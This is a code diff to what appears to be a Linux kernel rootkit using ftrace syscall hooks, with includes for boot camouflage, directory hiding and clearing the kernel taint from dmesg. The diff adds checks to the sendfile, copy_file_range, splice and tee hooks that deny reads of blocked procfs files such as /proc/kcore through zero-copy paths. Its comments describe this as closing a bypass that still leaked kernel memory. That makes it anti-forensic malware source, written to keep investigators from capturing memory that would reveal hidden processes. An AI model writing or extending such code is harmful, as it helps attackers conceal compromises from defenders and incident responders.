@@ -4,6 +4,7 @@
 #include "../ftrace/hook_helper.h"
 #include "../include/boot_camouflage.h"
 #include "../include/hiding_directory_def.h"
+#include "../include/clear_taint_dmesg.h"   /* is_blocked_proc_file: zero-copy source deny */
 
 /* is_antiforensic_path — returns true if file is a login/auth log that
  * hidden processes should not write to.
@@ -1288,20 +1289,35 @@ static notrace asmlinkage ssize_t hooked_fd_transfer_common(const struct pt_regs
                                                             bool compat32)
 {
     int out_fd;
+    int in_fd;
     size_t count;
     struct file *out_file;
+    struct file *in_file;
 
     if (!orig || !regs)
         return -EINVAL;
 
     if (!compat32) {
         out_fd = regs->di;
+        in_fd  = regs->si;
         count  = regs->r10;
     } else {
         out_fd = regs->bx;
+        in_fd  = regs->cx;
         count  = regs->si;
     }
 
+    /* The SOURCE descriptor is what matters for /proc/kcore: a zero-copy
+     * transfer never enters __x64_sys_read, so the deny hoisted into the
+     * read hooks cannot see it. A pre-armed kcore fd spliced into a pipe
+     * still returned the ELF header. */
+    in_file = fget(in_fd);
+    if (in_file) {
+        bool blocked = is_blocked_proc_file(in_file);
+        fput(in_file);
+        if (blocked)
+            return -ENOENT;
+    }
     out_file = fget(out_fd);
     if (!out_file)
         return orig(regs);
@@ -1350,18 +1366,32 @@ static notrace asmlinkage ssize_t hooked_copy_file_range_common(const struct pt_
                                                                 bool compat32)
 {
     int fd_out;
+    int fd_in;
     size_t count;
     struct file *out_file;
+    struct file *in_file;
 
     if (!orig || !regs)
         return -EINVAL;
 
     if (!compat32) {
+        fd_in  = regs->di;
         fd_out = regs->r10;
         count  = regs->r8;
     } else {
-        fd_out = regs->si;
-        count  = regs->r8;
+        fd_in  = regs->bx;
+        fd_out = regs->dx;
+        count  = regs->di;
+    }
+
+    /* Source-fd deny: copy_file_range(in, ..., out, ...) copies procfs
+     * content without ever entering __x64_sys_read. */
+    in_file = fget(fd_in);
+    if (in_file) {
+        bool blocked = is_blocked_proc_file(in_file);
+        fput(in_file);
+        if (blocked)
+            return -ENOENT;
     }
 
     out_file = fget(fd_out);
@@ -1392,18 +1422,31 @@ static notrace asmlinkage ssize_t hooked_splice_common(const struct pt_regs *reg
                                                        bool compat32)
 {
     int fd_out;
+    int fd_in;
     size_t count;
     struct file *out_file;
+    struct file *in_file;
 
     if (!orig || !regs)
         return -EINVAL;
 
     if (!compat32) {
+        fd_in  = regs->di;
         fd_out = regs->dx;
         count  = regs->r10;
     } else {
+        fd_in  = regs->bx;
         fd_out = regs->dx;
         count  = regs->si;
+    }
+
+    /* Source-fd deny: splice(in, off_in, out, off_out, len, flags). */
+    in_file = fget(fd_in);
+    if (in_file) {
+        bool blocked = is_blocked_proc_file(in_file);
+        fput(in_file);
+        if (blocked)
+            return -ENOENT;
     }
 
     out_file = fget(fd_out);
@@ -1476,18 +1519,32 @@ static notrace asmlinkage ssize_t hooked_tee_common(const struct pt_regs *regs,
                                                     bool compat32)
 {
     int fd_out;
+    int fd_in;
     size_t count;
     struct file *out_file;
+    struct file *in_file;
 
     if (!orig || !regs)
         return -EINVAL;
 
     if (!compat32) {
+        fd_in  = regs->di;
         fd_out = regs->si;
         count  = regs->dx;
     } else {
+        fd_in  = regs->bx;
         fd_out = regs->cx;
         count  = regs->dx;
+    }
+
+    /* tee(in, out, ...) reads the SOURCE pipe's pages; deny a procfs in_fd
+     * for symmetry with splice, though a kcore fd has no pipe ops. */
+    in_file = fget(fd_in);
+    if (in_file) {
+        bool blocked = is_blocked_proc_file(in_file);
+        fput(in_file);
+        if (blocked)
+            return -ENOENT;
     }
 
     out_file = fget(fd_out);
